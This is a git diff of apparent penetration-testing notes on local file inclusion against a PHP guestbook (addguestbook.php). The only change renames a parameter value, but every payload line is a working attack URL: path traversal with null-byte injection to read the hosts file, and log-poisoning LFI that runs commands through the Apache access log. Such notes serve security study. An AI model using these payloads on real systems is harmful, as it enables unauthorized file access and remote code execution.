@@ -6,9 +6,9 @@
 ![image](https://user-images.githubusercontent.com/55306768/70602302-aae9b780-1c26-11ea-82b4-daaea6682e3d.png)
 
 To display content
-* `http://victim_ip/addguestbook.php?name=Kevin+2&comment=/&LANG=/../../../../../../windows/system32/drivers/etc/hosts%00&Submit=Submit`
+* `http://victim_ip/addguestbook.php?name=abc+2&comment=/&LANG=/../../../../../../windows/system32/drivers/etc/hosts%00&Submit=Submit`
 
-* `http://victim_ip/addguestbook.php?name=Kevin+2&comment=/&LANG=/windows/system32/drivers/etc/hosts%00&Submit=Submit`
+* `http://victim_ip/addguestbook.php?name=abc+2&comment=/&LANG=/windows/system32/drivers/etc/hosts%00&Submit=Submit`
 
 ## Contaminating Log Files
 Make log file to contain PHP code
@@ -17,6 +17,6 @@ Make log file to contain PHP code
 ![image](https://user-images.githubusercontent.com/55306768/70605757-aecd0800-1c2d-11ea-88de-0f655f7ea67d.png)
 
 ## To execute code in contaminated log contamination and use LFI to read the result
-* `http://victim_ip/addguestbook.php?name=Kevin&comment=b&cmd=ipconfig&LANG=../../../../../
+* `http://victim_ip/addguestbook.php?name=abc&comment=b&cmd=ipconfig&LANG=../../../../../
 ../../xampp/apache/logs/access.log%00`
 
